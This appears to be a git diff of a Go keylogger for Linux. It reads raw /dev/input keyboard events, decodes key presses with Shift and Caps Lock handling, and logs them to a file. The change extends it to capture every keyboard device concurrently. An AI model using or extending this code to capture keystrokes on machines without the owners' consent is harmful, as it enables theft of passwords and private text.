@@ -23,11 +23,12 @@ var shiftPressed bool = false
 var capsLockActive bool = false
 
 // findKeyboardEvent sucht automatisch das richtige Keyboard-Event (inshallah)
-func findKeyboardEvent() (string, error) {
+func findKeyboardEvent() ([]string, error) {
 	basePath := "/dev/input/by-path"
 	entries, err := os.ReadDir(basePath)
+	result := make([]string, 0)
 	if err != nil {
-		return "", fmt.Errorf("could not read %s: %w", basePath, err)
+		return result, fmt.Errorf("could not read %s: %w", basePath, err)
 	}
 
 	for _, entry := range entries {
@@ -38,17 +39,46 @@ func findKeyboardEvent() (string, error) {
 			if err != nil {
 				continue
 			}
-			return filepath.Join("/dev/input", filepath.Base(target)), nil
+			result = append(result, filepath.Join("/dev/input", filepath.Base(target)))
 		}
 	}
+	if len(result) == 0 {
+		return result, fmt.Errorf("no keyboard event found in %s", basePath)
+	}
+	return result, nil
+}
 
-	return "", fmt.Errorf("no keyboard event found in %s", basePath)
+func logInputPath(path string, data chan (inputEvent)) {
+	f, err := os.Open(path)
+	if err != nil {
+		fmt.Fprintln(os.Stderr, "Error opening keyboard device:", err)
+		os.Exit(2)
+	}
+	defer f.Close()
+
+	b1 := make([]byte, 24)
+	for {
+		_, err := f.Read(b1)
+		if err != nil {
+			fmt.Println("Error reading input event:", err)
+			return
+		}
+
+		ie := newInputEvent()
+		ie.inputType = int(binary.LittleEndian.Uint16(b1[16:18]))
+		ie.inputCode = int(binary.LittleEndian.Uint16(b1[18:20]))
+		ie.inputValue = int(binary.LittleEndian.Uint32(b1[20:24]))
+
+		if ie.inputType == 1 {
+			data <- *ie
+		}
+	}
 }
 
 func main() {
 	codes := mapCodes("/usr/include/linux/input-event-codes.h")
 	// bei mir event2
-	path, err := findKeyboardEvent()
+	paths, err := findKeyboardEvent()
 	if err != nil {
 		fmt.Fprintln(os.Stderr, "Error while trying to find the keyboard event:", err)
 		os.Exit(1)
@@ -63,7 +93,7 @@ func main() {
 	}
 	defer logFile.Close()
 
-	fmt.Println("Using keyboard event:", path)
+	fmt.Println("Using keyboard event:", paths)
 	fmt.Println("Logging keys to:", logFilePath)
 
 	var wg sync.WaitGroup
@@ -71,32 +101,16 @@ func main() {
 
 	data := make(chan inputEvent)
 
+	for _, path := range paths {
+		wg.Add(1)
+		go func(path string, data chan (inputEvent)) {
+			logInputPath(path, data)
+			defer wg.Done()
+		}(path, data)
+	}
+
 	go func() {
-		defer wg.Done()
-		f, err := os.Open(path)
-		if err != nil {
-			fmt.Fprintln(os.Stderr, "Error opening keyboard device:", err)
-			os.Exit(2)
-		}
-		defer f.Close()
 
-		b1 := make([]byte, 24)
-		for {
-			_, err := f.Read(b1)
-			if err != nil {
-				fmt.Println("Error reading input event:", err)
-				return
-			}
-
-			ie := newInputEvent()
-			ie.inputType = int(binary.LittleEndian.Uint16(b1[16:18]))
-			ie.inputCode = int(binary.LittleEndian.Uint16(b1[18:20]))
-			ie.inputValue = int(binary.LittleEndian.Uint32(b1[20:24]))
-
-			if ie.inputType == 1 {
-				data <- *ie
-			}
-		}
 	}()
 
 	go func() {
@@ -113,12 +127,9 @@ func main() {
 				}
 				continue
 			}
-			if key == "CAPSLOCK" {
-				fmt.Println(keylog.inputValue)
-				if keylog.inputValue == 1 {
-					capsLockActive = !capsLockActive
-					continue
-				}
+			if key == "CAPSLOCK" && keylog.inputValue == 1 {
+				capsLockActive = !capsLockActive
+				continue
 			}
 
 			if keylog.inputValue > 0 {
@@ -132,7 +143,7 @@ func main() {
 					fmt.Print(" ")
 				} else {
 					char := key
-					fmt.Println(isUpper)
+
 					if isUpper {
 						char = strings.ToUpper(char)
 					} else {
